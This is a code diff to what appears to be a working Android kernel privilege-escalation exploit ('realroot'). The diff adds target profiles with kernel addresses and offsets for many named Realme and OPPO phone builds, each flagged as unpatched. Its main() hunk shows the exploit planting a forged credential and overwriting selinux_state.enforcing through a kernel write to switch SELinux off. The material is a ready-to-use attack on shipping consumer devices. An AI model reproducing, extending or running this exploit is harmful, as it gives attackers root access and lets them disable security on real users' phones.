  * Realme P3 Pro build 1300 - Linux 6.1.157-android14-11-o-g00d81d97d759.
- *
- * Same kernel release string as gt6t-1310 above (Realme ships one GKI Image
- * per commit for all of these phones), so there is nothing new to derive:
- * the field values are copied from profile_gt6t_1310, which itself was
- * derived from this exact build on RMX3851 16.0.5.1300. The entry exists
- * only so the P3 Pro is reported (and logged) under its own name; the
- * device_match keeps it from shadowing gt6t-1310 on other phones.
- * Verify with `realroot leak` before the first `fake` on 16.0.5.1300.
+ * Device-pinned copy of gt6t-1310 for the P3 Pro label.
  */
 static const struct target_profile profile_p3pro_1300 = {
     "p3pro-1300",
@@ -2550,22 +2445,14 @@ static const struct target_profile profile_p3pro_1300 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     "RE6079",               /* device_match: RMX5032xx (P3 Pro) prefix */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme GT7 (RMX5061) Android 16 -
- *   Linux 6.1.157-android14-11-o-g78d995d4a8ab, 4K pages.
- *
- * Derived with tools/derive_profile.py from /sdcard/boot.img (boot
- * header v4, LZ4-legacy kernel) pulled from a GT7 on Realme UI 7.
- * Same MediaTek GKI layout as profile_p4_1300 / profile_p3ultra_1310:
- * every static matches those profiles exactly; only copy_process and
- * the task-alloc site moved. Verified from the image's embedded
- * IKCONFIG: VA_BITS=39, LSM order has integrity immediately before
- * selinux (SELINUX_CRED_OFF 0); cred_init creates the cred cache
- * with size 0xb0 (slab class 0xc0). begin_new_exec calls
- * posix_cpu_timers_exit at +0x6bc => pre-fix / vulnerable.
- * Verify with target, then probe, then leak before the first fake.
+ *   Linux 6.1.157-android14-11-o-g78d995d4a8ab.
+ * Same GKI layout as p4-1300; copy_process and task alloc site differ.
+ * Pre-fix at +0x6bc.
  */
 static const struct target_profile profile_gt7_a16 = {
     "gt7-a16",
@@ -2586,21 +2473,13 @@ static const struct target_profile profile_gt7_a16 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme P3 Ultra (RMX5030) build 17.0.1.201 -
- *   Linux 6.1.172-android14-11-o-gf87ad508a2ff, 4K pages.
- *
- * Derived with tools/derive_profile.py from the stock boot.img
- * (LZ4-legacy kernel). Survey low21s confirmed: timer 0x1b0548,
- * task 0x1c3a04 => copy_process 0x1c38a4. The earlier tentative
- * profile borrowed gt7-a16 statics and panicked on fake; every
- * data static has moved in 6.1.172 (selinux 0xa28f350, panic
- * 0xa03b0cc, root_user 0xa060b80). Verified from IKCONFIG:
- * VA_BITS=39, integrity immediately before selinux. Pre-fix at
- * begin_new_exec+0x69c. Probe/leak already passed on device;
- * verify target/probe/leak again before fake with this build.
+ *   Linux 6.1.172-android14-11-o-gf87ad508a2ff.
+ * 6.1.172 moved the data statics. Pre-fix at +0x69c.
  */
 static const struct target_profile profile_p3ultra_1702 = {
     "p3ultra-1702",
@@ -2621,18 +2500,40 @@ static const struct target_profile profile_p3ultra_1702 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
+};
+
+/*
+ * OPPO Reno13 5G (CPH2689) ColorOS 16 build 16.0.5.1301 -
+ *   Linux 6.1.157-android14-11-o-gbf9fbdc161f1.
+ * Values match p3ultra-1310 except the release string. Pre-fix at +0x6bc.
+ */
+static const struct target_profile profile_reno13_cos16 = {
+    "reno13-cos16",
+    "6.1.157-android14-11-o-gbf9fbdc161f1",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc00859c1dcULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x19c1dcULL,            /* timer_site_low21                        */
+    0xffffffc00a27d0a8ULL,  /* selinux_state_static                    */
+    0xffffffc00a02b2c8ULL,  /* panic_on_warn_static                    */
+    0x1cdf7cULL,            /* copy_process_low21                      */
+    0xffffffc00a050d40ULL,  /* root_user_static                        */
+    0xffffffc00a050ab0ULL,  /* init_user_ns_static                     */
+    0xffffffc00a0525c8ULL,  /* init_ucounts_static                     */
+    0xffffffc00a052060ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffffffffffffULL,  /* linear_max (widened for VA39 direct map) */
+    0x1ce0dcULL,            /* task_alloc_site_low21: copy_process+0x160 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
+    NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * OPPO Reno13 5G (CPH2689) build 17.0.1.210 -
- *   Linux 6.1.172-android14-11-o-gf87ad508a2ff, 4K pages.
- *
- * Derived with tools/derive_profile.py from the stock boot.img. The
- * kernel image differs from profile_p3ultra_1702 only in build metadata
- * (version strings), and every derived address, offset, BTF layout and
- * LSM value matches it exactly. begin_new_exec calls posix_cpu_timers_exit
- * at +0x69c => pre-fix / vulnerable. device_match pins this label ahead
- * of the generic p3ultra-1702 profile for the same kernel string.
+ *   Linux 6.1.172-android14-11-o-gf87ad508a2ff.
+ * Device-pinned copy of p3ultra-1702. Pre-fix at +0x69c.
  */
 static const struct target_profile profile_reno13_1701 = {
     "reno13-1701",
@@ -2653,22 +2554,13 @@ static const struct target_profile profile_reno13_1701 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     "CPH2689",              /* device_match: Reno13 5G model prefix    */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme P3 (RMX5070) build 17.0.1.201 -
- *   Linux 6.1.157-android14-11-o-g459d796344bf, 4K pages.
- *
- * Derived with tools/derive_profile.py from boot.img (header v4,
- * uncompressed kernel) supplied for this build. Every static
- * matches profile_gt6_1701 (same Snapdragon COS17 layout);
- * timer site / copy_process / task site are this kernel's own
- * values. Verified from the image's embedded IKCONFIG:
- * VA_BITS=39, LSM order has integrity immediately before selinux
- * (SELINUX_CRED_OFF 0); cred_init creates the cred cache with
- * size 0xb0 (slab class 0xc0). begin_new_exec calls
- * posix_cpu_timers_exit at +0x5fc => pre-fix / vulnerable.
- * Verify with target, then probe, then leak before fake.
+ *   Linux 6.1.157-android14-11-o-g459d796344bf.
+ * Same layout as gt6-1701; timer/copy/task sites differ. Pre-fix at +0x5fc.
  */
 static const struct target_profile profile_p3_1701 = {
     "p3-1701",
@@ -2689,19 +2581,13 @@ static const struct target_profile profile_p3_1701 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme GT7 (RMX5061) build 17.0.2.300 -
- *   Linux 6.1.172-android14-11-o-gda8dce8b8555, 4K pages.
- *
- * Derived with tools/derive_profile.py from the stock boot.img
- * (LZ4-legacy kernel). Statics match profile_p3ultra_1702
- * (same 6.1.172 MediaTek GKI layout); timer site and
- * copy_process/task sites are this kernel's own values.
- * Verified from IKCONFIG: VA_BITS=39, integrity immediately
- * before selinux. Pre-fix at begin_new_exec+0x69c.
- * Verify with target, then probe, then leak before fake.
+ *   Linux 6.1.172-android14-11-o-gda8dce8b8555.
+ * Statics match p3ultra-1702; timer/copy/task sites differ. Pre-fix at +0x69c.
  */
 static const struct target_profile profile_gt7_1702 = {
     "gt7-1702",
@@ -2722,19 +2608,13 @@ static const struct target_profile profile_gt7_1702 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * OPPO Reno14 5G (CPH2737) ColorOS 17 -
- *   Linux 6.1.157-android14-11-o-gad1c2d96acb2, 4K pages.
- *
- * Derived with tools/derive_profile.py from the stock boot.img
- * (LZ4-legacy kernel). Same MediaTek GKI family as
- * profile_p4_1300 / profile_gt7_a16; selinux_state differs,
- * timer/copy/task sites are this kernel's own. Verified from
- * IKCONFIG: VA_BITS=39, integrity immediately before selinux.
- * Pre-fix at begin_new_exec+0x6ac. Verify with target, then
- * probe, then leak before fake.
+ *   Linux 6.1.157-android14-11-o-gad1c2d96acb2.
+ * Same GKI family as p4-1300; selinux_state and sites differ. Pre-fix at +0x6ac.
  */
 static const struct target_profile profile_reno14_cos17 = {
     "reno14-cos17",
@@ -2755,17 +2635,13 @@ static const struct target_profile profile_reno14_cos17 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     NULL,                   /* device_match: any device                */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * OPPO K13 (CPH2729) build 17.0.1.200 -
- *   Linux 6.1.157-android14-11-o-gfa18a61ca1b1, 4K pages.
- *
- * Same kernel image as profile_gt6_1701 (verified field-for-field
- * by derivation from the K13 boot.img): every offset identical,
- * only the label differs so the profile reads k13-1701 on K13
- * hardware instead of gt6-1701. device_match pins it ahead of
- * the generic gt6t/gt6 match for the same kernel string.
+ *   Linux 6.1.157-android14-11-o-gfa18a61ca1b1.
+ * Device-pinned copy of gt6-1701.
  */
 static const struct target_profile profile_k13_1701 = {
     "k13-1701",
@@ -2786,19 +2662,13 @@ static const struct target_profile profile_k13_1701 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_1,
     "CPH2729",              /* device_match: K13 ro.product.model prefix */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * OPPO K13 Turbo (CPH2761) Android 17 -
- *   Linux 6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k, 4K pages.
- *
- * Derived from the stock boot.img with tools/derive_profile.py and
- * cross-checked with the upstream timer-extract tool. BTF layout:
- * task_struct 0x12c0 (dynamic max 0x16c0), cred 0xb8 (slab 0xc0),
- * k_itimer 0x108, task->cred 0x820, cred uid offset 8. LSM metadata
- * confirms selinux is the only cred-blob LSM (offset 0). begin_new_exec
- * calls posix_cpu_timers_exit at +0x424, after exec_mmap and
- * exec_task_namespaces => pre-fix / vulnerable.
+ *   Linux 6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k.
+ * Pre-fix at +0x424.
  */
 static const struct target_profile profile_k13t_1701 = {
     "k13t-1701",
@@ -2819,17 +2689,13 @@ static const struct target_profile profile_k13t_1701 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_6,
     "CPH2761",              /* device_match: K13 Turbo model prefix    */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme GT 7 Pro (RMX5011) Android 17 -
- *   Linux 6.6.118-android15-8-gcfe96e1b603c-ab16683816-4k, 4K pages.
- *
- * Same 6.6.118 GKI layout as profile_k13t_1701 except the timer call
- * site moved by 0x24. Verified from the stock boot.img: BTF layout,
- * cred/task offsets, data symbols and LSM metadata all match; timer
- * site 0x195d6c, copy_process 0xab7fc, task alloc site 0xab93c.
- * begin_new_exec is still pre-fix (posix_cpu_timers_exit at +0x424).
+ *   Linux 6.6.118-android15-8-gcfe96e1b603c-ab16683816-4k.
+ * Same 6.6 layout as k13t-1701; timer site differs. Pre-fix at +0x424.
  */
 static const struct target_profile profile_gt7pro_1701 = {
     "gt7pro-1701",
@@ -2850,15 +2716,13 @@ static const struct target_profile profile_gt7pro_1701 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_6,
     "RMX5011",              /* device_match: GT 7 Pro model prefix     */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 /*
  * Realme GT 7T (RMX5085) Android 17 -
- *   Linux 6.6.118-android15-8-g443a198f58bf-ab16467009-4k, 4K pages.
- *
- * Shares every derived address and offset with profile_gt7pro_1701
- * (same 6.6.118 GKI layout); only the release string differs.
- * begin_new_exec is still pre-fix (posix_cpu_timers_exit at +0x424).
+ *   Linux 6.6.118-android15-8-g443a198f58bf-ab16467009-4k.
+ * Values match gt7pro-1701 except the release string.
  */
 static const struct target_profile profile_gt7t_1701 = {
     "gt7t-1701",
@@ -2879,6 +2743,136 @@ static const struct target_profile profile_gt7t_1701 = {
     0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
     LAYOUT_6_6,
     "RMX5085",              /* device_match: GT 7T model prefix        */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
+};
+
+/*
+ * Realme 16 Pro (RMX5120) ColorOS 17 build 17.0.1.200 (EX01) -
+ *   Linux 6.1.172-android14-11-o-gf87ad508a2ff.
+ * Device-pinned copy of p3ultra-1702. Pre-fix at +0x69c.
+ */
+static const struct target_profile profile_rmx5120_cos17 = {
+    "rmx5120-cos17",
+    "6.1.172-android14-11-o-gf87ad508a2ff",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc0085b0548ULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x1b0548ULL,            /* timer_site_low21                        */
+    0xffffffc00a28f350ULL,  /* selinux_state_static                    */
+    0xffffffc00a03b0ccULL,  /* panic_on_warn_static                    */
+    0x1c38a4ULL,            /* copy_process_low21                      */
+    0xffffffc00a060b80ULL,  /* root_user_static                        */
+    0xffffffc00a0608f0ULL,  /* init_user_ns_static                     */
+    0xffffffc00a062408ULL,  /* init_ucounts_static                     */
+    0xffffffc00a061ea0ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffffffffffffULL,  /* linear_max (widened for VA39 direct map) */
+    0x1c3a04ULL,            /* task_alloc_site_low21: copy_process+0x160 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
+    "RMX5120",              /* device_match: Realme 16 Pro model prefix */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
+};
+
+/*
+ * Realme C100x (RMX5266) ColorOS 17 build 17.0.1.210 (EX01) -
+ *   Linux 6.18.21-android17-5-o-g0c713bb30395-4k.
+ * 6.18 layout: task_struct 0x1280, cred 0xb8, k_itimer 0x180,
+ * task->cred 0x908, SELinux cred offset 0x10. Pre-fix at +0x440.
+ * Slab order 1 assumes 15 or fewer CPUs; 16+ CPUs need order 2.
+ */
+static const struct target_profile profile_rmx5266_cos17 = {
+    "rmx5266-cos17",
+    "6.18.21-android17-5-o-g0c713bb30395-4k",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc080211208ULL,  /* static_timer_site: do_timer_create+0xe8 */
+    0x11208ULL,             /* timer_site_low21                        */
+    0xffffffc0829d8658ULL,  /* selinux_state_static                    */
+    0xffffffc08272bf10ULL,  /* panic_on_warn_static                    */
+    0xf3f34ULL,             /* copy_process_low21                      */
+    0xffffffc082751488ULL,  /* root_user_static                        */
+    0xffffffc0827511d8ULL,  /* init_user_ns_static                     */
+    0xffffffc082753008ULL,  /* init_ucounts_static                     */
+    0xffffffc082752b48ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffffffffffffULL,  /* linear_max (widened for VA39 direct map) */
+    0xf4c10ULL,             /* task_alloc_site_low21: dup_task_struct+0x54 */
+    0x1280ULL,              /* task_alloc_bytes (fallback only)        */
+    "android17-6.18",       /* kmi                                     */
+    0x180ULL,               /* timer_alloc                             */
+    0xb8ULL,                /* cred_req                                */
+    0xc0ULL,                /* cred_alloc                              */
+    8U,                     /* cred_uid_off                            */
+    0x908ULL,               /* off_task_cred                           */
+    16U,                    /* selinux_cred_off                        */
+    0x1780ULL,              /* task_alloc_max                          */
+    NULL,                   /* device_match: unique kernel build       */
+    0xe0U,                  /* k_itimer_it_off                         */
+    24U,                    /* trace_req_off                           */
+    32U,                    /* trace_alloc_off                         */
+};
+
+/*
+ * Realme 16 (RMX5171) ColorOS 17 build 17.0.0.120 (EX01) -
+ *   Linux 6.18.21-android17-5-o-g7ce1be52d785-4k.
+ * Same 6.18 layout as rmx5266-cos17; timer site differs. Pre-fix at +0x440.
+ * Slab order 1 assumes 15 or fewer CPUs.
+ */
+static const struct target_profile profile_rmx5171_cos17 = {
+    "rmx5171-cos17",
+    "6.18.21-android17-5-o-g7ce1be52d785-4k",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc080211170ULL,  /* static_timer_site: do_timer_create+0xe8 */
+    0x11170ULL,             /* timer_site_low21                        */
+    0xffffffc0829d8658ULL,  /* selinux_state_static                    */
+    0xffffffc08272bf10ULL,  /* panic_on_warn_static                    */
+    0xf3f34ULL,             /* copy_process_low21                      */
+    0xffffffc082751488ULL,  /* root_user_static                        */
+    0xffffffc0827511d8ULL,  /* init_user_ns_static                     */
+    0xffffffc082753008ULL,  /* init_ucounts_static                     */
+    0xffffffc082752b48ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffffffffffffULL,  /* linear_max (widened for VA39 direct map) */
+    0xf4c10ULL,             /* task_alloc_site_low21: dup_task_struct+0x54 */
+    0x1280ULL,              /* task_alloc_bytes (fallback only)        */
+    "android17-6.18",       /* kmi                                     */
+    0x180ULL,               /* timer_alloc                             */
+    0xb8ULL,                /* cred_req                                */
+    0xc0ULL,                /* cred_alloc                              */
+    8U,                     /* cred_uid_off                            */
+    0x908ULL,               /* off_task_cred                           */
+    16U,                    /* selinux_cred_off                        */
+    0x1780ULL,              /* task_alloc_max                          */
+    NULL,                   /* device_match: unique kernel build       */
+    0xe0U,                  /* k_itimer_it_off                         */
+    24U,                    /* trace_req_off                           */
+    32U,                    /* trace_alloc_off                         */
+};
+
+/*
+ * OPPO K14 Plus 5G (CPH3009) ColorOS 17 build 17.0.1.201 (EX01C30P01) -
+ *   Linux 6.1.172-android14-11-g91529065029f-ab16631367.
+ * Task allocation is in dup_task_struct. Pre-fix at +0x3e8.
+ */
+static const struct target_profile profile_k14plus_cos17 = {
+    "k14plus-cos17",
+    "6.1.172-android14-11-g91529065029f-ab16631367",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc008193290ULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x193290ULL,            /* timer_site_low21                        */
+    0xffffffc00a27d848ULL,  /* selinux_state_static                    */
+    0xffffffc00a02ac0cULL,  /* panic_on_warn_static                    */
+    0xa9a98ULL,             /* copy_process_low21                      */
+    0xffffffc00a0505c0ULL,  /* root_user_static                        */
+    0xffffffc00a050330ULL,  /* init_user_ns_static                     */
+    0xffffffc00a051e48ULL,  /* init_ucounts_static                     */
+    0xffffffc00a0518e0ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
+    0xaba24ULL,             /* task_alloc_site_low21: dup_task_struct+0x54 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    LAYOUT_6_1,
+    "CPH3009",              /* device_match: K14 Plus model prefix     */
+    0U, 0U, 0U,             /* k_itimer_it_off, trace offsets: 0 = defaults */
 };
 
 static const struct target_profile *const g_profiles[] = {
@@ -2894,6 +2888,7 @@ static const struct target_profile *const g_profiles[] = {
     &profile_p4_1300,
     &profile_p4_1700,
     &profile_gt7_a16,
+    &profile_reno13_cos16,
     &profile_reno13_1701,
     &profile_p3ultra_1702,
     &profile_p3_1701,
@@ -2903,6 +2898,10 @@ static const struct target_profile *const g_profiles[] = {
     &profile_k13t_1701,
     &profile_gt7pro_1701,
     &profile_gt7t_1701,
+    &profile_rmx5120_cos17,
+    &profile_rmx5266_cos17,
+    &profile_rmx5171_cos17,
+    &profile_k14plus_cos17,
 };
 
 #define NPROFILES (sizeof(g_profiles) / sizeof(g_profiles[0]))
@@ -3057,7 +3056,7 @@ static void survey_group(const unsigned char *raw, size_t n, int pid,
     static struct survey_cand cands[128];
     int nc = 0;
 
-    for (size_t i = 8; i + 32 <= n; i += 4)
+    for (size_t i = 8; i + TRACE_ALLOC_OFF + 8 <= n; i += 4)
     {
         unsigned long long site, ptr, req, alloc, low21;
         int found = -1, k;
@@ -3066,8 +3065,8 @@ static void survey_group(const unsigned char *raw, size_t n, int pid,
             continue;
         site = u64(raw, i);
         ptr = u64(raw, i + 8);
-        req = u64(raw, i + 16);
-        alloc = u64(raw, i + 24);
+        req = u64(raw, i + TRACE_REQ_OFF);
+        alloc = u64(raw, i + TRACE_ALLOC_OFF);
         if (!is_kernel_ptr(site) || !is_kernel_ptr(ptr))
             continue;
         if (req != alloc || req < 0x40 || req > 0x2000)
@@ -3322,6 +3321,10 @@ int main(int argc, char **argv)
             park_forever("no KASLR slide");
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
+        /* Zero only selinux_state.enforcing. Target selinux_state - 7 so the
+         * 8-byte write ends at enforcing and leaves checkreqprot/initialized
+         * intact. The preceding 4-byte qspinlock is zero while unlocked.
+         * Targeting selinux_state itself clears initialized and breaks setcontext. */
         if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
                         "selinux", raw, NULL))
             park_forever("selinux write failed");
@@ -3361,7 +3364,14 @@ int main(int argc, char **argv)
     {
         int st = 0;
 
-        if (waitpid(C, &st, 0) == C)
+        if (g_fake_stage)
+        {
+            if (waitpid(C, &st, WNOHANG) == C)
+                logf("[+] child exit status=%#x\n", st);
+            else
+                logf("[+] child %d parked holding fake cred\n", C);
+        }
+        else if (waitpid(C, &st, 0) == C)
             logf("[+] child exit status=%#x\n", st);
     }
     if (g_fake_stage)
